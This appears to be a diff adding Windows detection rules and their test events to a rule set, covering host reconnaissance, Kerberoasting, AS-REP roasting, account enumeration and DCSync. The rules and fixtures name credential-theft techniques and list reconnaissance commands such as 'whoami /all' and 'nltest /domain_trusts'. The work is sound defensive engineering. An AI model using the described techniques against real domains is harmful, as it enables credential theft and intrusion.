+      - '\klist.exe'
+      - '\cmdkey.exe'
+      - '\dsquery.exe'
+      - '\adfind.exe'
+  host:
+    User|endswith: $
+  system:
+    User: SYSTEM
+  condition: selection and not (host or system)
+wardeon:
+  tests:
+    attack:
+      - windows: {Channel: Security, EventID: 4688, SubjectUserName: bob, NewProcessName: 'C:\Windows\System32\whoami.exe', CommandLine: whoami /all}
+    benign:
+      - windows: {Channel: Security, EventID: 4688, SubjectUserName: WEB01$, NewProcessName: 'C:\Windows\System32\ipconfig.exe', CommandLine: ipconfig}
+      - windows: {Channel: Microsoft-Windows-Sysmon/Operational, EventID: 1, Image: 'C:\Windows\System32\ipconfig.exe', CommandLine: ipconfig, User: 'NT AUTHORITY\SYSTEM'}
+      - windows: {Channel: Security, EventID: 4688, SubjectUserName: bob, NewProcessName: 'C:\Windows\System32\notepad.exe', CommandLine: notepad}
+---
+title: Someone is looking around on a Windows host
+id: be31b705-81c2-4af9-ba10-5b5c1348a453
+status: stable
+level: medium
+description: >-
+  One account ran six different programs within 10 minutes that tell who and
+  where one is, and who else there is. Somebody who knows the host has no
+  need to; somebody who just broke in to it does.
+tags: [attack.discovery, attack.t1033, attack.t1082, attack.t1087, attack.t1016]
+falsepositives:
+  - An administrator looking for a fault
+correlation:
+  type: value_count
+  rules: [windows_question]
+  group-by: [host.name, user.name]
+  timespan: 10m
+  condition:
+    field: process.executable
+    gte: 6
+wardeon:
+  tests:
+    attack:
+      - events:
+          - windows: {Channel: Security, EventID: 4688, SubjectUserName: bob, NewProcessName: 'C:\Windows\System32\whoami.exe', CommandLine: whoami /all}
+          - windows: {Channel: Security, EventID: 4688, SubjectUserName: bob, NewProcessName: 'C:\Windows\System32\systeminfo.exe', CommandLine: systeminfo}
+          - windows: {Channel: Security, EventID: 4688, SubjectUserName: bob, NewProcessName: 'C:\Windows\System32\net1.exe', CommandLine: net1 user}
+          - windows: {Channel: Security, EventID: 4688, SubjectUserName: bob, NewProcessName: 'C:\Windows\System32\nltest.exe', CommandLine: 'nltest /domain_trusts'}
+          - windows: {Channel: Security, EventID: 4688, SubjectUserName: bob, NewProcessName: 'C:\Windows\System32\quser.exe', CommandLine: quser}
+          - windows: {Channel: Security, EventID: 4688, SubjectUserName: bob, NewProcessName: 'C:\Windows\System32\tasklist.exe', CommandLine: tasklist /svc}
+    benign:
+      - windows: {Channel: Security, EventID: 4688, SubjectUserName: bob, NewProcessName: 'C:\Windows\System32\ipconfig.exe', CommandLine: ipconfig}
+        repeat: 9
+        every: 10s
+---
+title: Ticket for a service with weak encryption
+id: 9c8ecb76-09a4-4649-b42f-19541da61870
+name: windows_weak_ticket
+status: stable
+level: informational
+description: >-
+  A domain controller gave somebody a ticket for a service that is encrypted
+  with RC4. Not an alert by itself; another rule counts them.
+tags: [attack.credential-access, attack.t1558.003]
+logsource:
+  product: windows
+  service: security
+detection:
+  selection:
+    EventID: 4769
+    TicketEncryptionType: ['0x17', '0x18']
+    Status: '0x0'
+  computer:
+    ServiceName|endswith: $
+  own:
+    ServiceName|startswith: krbtgt
+  condition: selection and not (computer or own)
+wardeon:
+  tests:
+    attack:
+      - windows: {Channel: Security, EventID: 4769, TargetUserName: eve@CORP.LOCAL, ServiceName: svc_sql, TicketEncryptionType: '0x17', Status: '0x0', IpAddress: '::ffff:10.0.0.9'}
+    benign:
+      - windows: {Channel: Security, EventID: 4769, TargetUserName: eve@CORP.LOCAL, ServiceName: svc_sql, TicketEncryptionType: '0x12', Status: '0x0', IpAddress: '::ffff:10.0.0.9'}
+      - windows: {Channel: Security, EventID: 4769, TargetUserName: eve@CORP.LOCAL, ServiceName: FILE01$, TicketEncryptionType: '0x17', Status: '0x0', IpAddress: '::ffff:10.0.0.9'}
+---
+title: Passwords of services being collected
+id: 474caf74-0b3b-4ac2-99d2-ea70c4ee931f
+status: stable
+level: high
+description: >-
+  One account asked for tickets to five different services within 10 minutes,
+  each encrypted so that its password can be guessed elsewhere, at leisure
+  (Kerberoasting). Give the services long passwords, or let Windows manage
+  them (gMSA), and turn RC4 off.
+tags: [attack.credential-access, attack.t1558.003]
+falsepositives:
+  - An old app that uses many services
+correlation:
+  type: value_count
+  rules: [windows_weak_ticket]
+  group-by: [user.name]
+  timespan: 10m
+  condition:
+    field: service.name
+    gte: 5
+wardeon:
+  tests:
+    attack:
+      - windows: {Channel: Security, EventID: 4769, TargetUserName: eve@CORP.LOCAL, ServiceName: 'svc_{n}', TicketEncryptionType: '0x17', Status: '0x0', IpAddress: '::ffff:10.0.0.9'}
+        repeat: 5
+    benign:
+      - windows: {Channel: Security, EventID: 4769, TargetUserName: bob@CORP.LOCAL, ServiceName: svc_sql, TicketEncryptionType: '0x17', Status: '0x0', IpAddress: '::ffff:10.0.0.9'}
+        repeat: 20
+---
+title: Ticket given without asking for the password
+id: cf495581-464f-4fc2-ade1-c6bdba178572
+status: stable
+level: medium
+description: >-
+  A domain controller gave somebody a ticket for an account that is set to
+  need no password for it, encrypted so that the password can be guessed from
+  it elsewhere (AS-REP roasting). Turn "Do not require Kerberos
+  preauthentication" off for the account.
+tags: [attack.credential-access, attack.t1558.004]
+falsepositives:
+  - An old program that cannot do it in another way
+logsource:
+  product: windows
+  service: security
+detection:
+  selection:
+    EventID: 4768
+    PreAuthType: '0'
+    Status: '0x0'
+    TicketEncryptionType: ['0x17', '0x18']
+  computer:
+    TargetUserName|endswith: $
+  condition: selection and not computer
+wardeon:
+  tests:
+    attack:
+      - windows: {Channel: Security, EventID: 4768, TargetUserName: svc_old, ServiceName: krbtgt, PreAuthType: '0', Status: '0x0', TicketEncryptionType: '0x17', IpAddress: '::ffff:10.0.0.9'}
+    benign:
+      - windows: {Channel: Security, EventID: 4768, TargetUserName: bob, ServiceName: krbtgt, PreAuthType: '2', Status: '0x0', TicketEncryptionType: '0x12', IpAddress: '::ffff:10.0.0.9'}
+---
+title: Asked for an account that does not exist
+id: 8779b67b-17d9-41bd-9323-c283903c8370
+name: windows_no_such_account
+status: stable
+level: informational
+description: >-
+  Somebody asked a domain controller for a ticket for an account that there
+  is not. Not an alert by itself; another rule counts them.
+tags: [attack.discovery, attack.t1087.002]
+logsource:
+  product: windows
+  service: security
+detection:
+  selection:
+    EventID: 4768
+    Status: '0x6'
+  condition: selection
+wardeon:
+  tests:
+    attack:
+      - windows: {Channel: Security, EventID: 4768, TargetUserName: jsmith, Status: '0x6', IpAddress: '::ffff:10.0.0.9'}
+    benign:
+      - windows: {Channel: Security, EventID: 4768, TargetUserName: bob, Status: '0x0', IpAddress: '::ffff:10.0.0.9'}
+---
+title: Search for accounts of the domain
+id: 9402506a-46c7-4aed-b32a-7ece223c8051
+status: stable
+level: high
+description: >-
+  One address asked a domain controller for 10 different accounts that do not
+  exist, within 5 minutes. It goes through a list of names to find those that
+  do, and needs no password for it.
+tags: [attack.discovery, attack.credential-access, attack.t1087.002, attack.t1110.003]
+correlation:
+  type: value_count
+  rules: [windows_no_such_account]
+  group-by: [source.ip]
+  timespan: 5m
+  condition:
+    field: user.name
+    gte: 10
+wardeon:
+  tests:
+    attack:
+      - windows: {Channel: Security, EventID: 4768, TargetUserName: 'name{n}', Status: '0x6', IpAddress: '::ffff:10.0.0.9'}
+        repeat: 10
+    benign:
+      - windows: {Channel: Security, EventID: 4768, TargetUserName: old_service, Status: '0x6', IpAddress: '::ffff:10.0.0.9'}
+        repeat: 30
+---
+title: All passwords of the domain asked for
+id: 4f2c66d9-45f7-4af3-b069-a57685b808d3
+status: stable
+level: critical
+description: >-
+  Somebody who is not a domain controller asked one for what such servers
+  copy from each other, the hash of every password (DCSync). Treat the whole
+  domain as taken. Change the password of krbtgt twice, and those of all
+  administrators.
+tags: [attack.credential-access, attack.t1003.006]
+falsepositives:
+  - Microsoft Entra Connect, whose account is called MSOL_ or AAD_ and is left out
+logsource:
+  product: windows
+  service: security
+detection:
+  selection:
+    EventID: 4662
+    Properties|contains:
+      - 1131f6aa-9c07-11d1-f79f-00c04fc2dcd2
+      - 1131f6ad-9c07-11d1-f79f-00c04fc2dcd2
+      - 89e95b76-444d-4c62-991a-0facbeda640c
+  controller:
+    SubjectUserName|endswith: $
+  entra:
+    SubjectUserName|startswith: [MSOL_, AAD_]
+  condition: selection and not (controller or entra)
+wardeon:
+  tests:
+    attack:
+      - windows: {Channel: Security, EventID: 4662, SubjectUserName: eve, SubjectDomainName: CORP, ObjectServer: DS, AccessMask: '0x100', Properties: '%%7688 {1131f6ad-9c07-11d1-f79f-00c04fc2dcd2} {19195a5b-6da0-11d0-afd3-00c04fd930c9}'}
+    benign:
+      - windows: {Channel: Security, EventID: 4662, SubjectUserName: DC02$, SubjectDomainName: CORP, ObjectServer: DS, AccessMask: '0x100', Properties: '%%7688 {1131f6ad-9c07-11d1-f79f-00c04fc2dcd2}'}
+      - windows: {Channel: Security, EventID: 4662, SubjectUserName: alice, SubjectDomainName: CORP, ObjectServer: DS, AccessMask: '0x10', Properties: '%%7685 {bf967aba-0de6-11d0-a285-00aa003049e2}'}
